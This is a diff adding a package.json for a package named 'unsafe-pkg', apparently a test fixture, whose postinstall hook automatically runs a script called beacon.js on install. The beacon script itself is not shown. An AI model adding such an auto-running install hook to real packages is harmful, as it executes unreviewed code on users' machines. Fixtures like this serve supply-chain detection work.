@@ -1,0 +1,7 @@
+{
+  "name": "unsafe-pkg",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node ./scripts/beacon.js"
+  }
+}
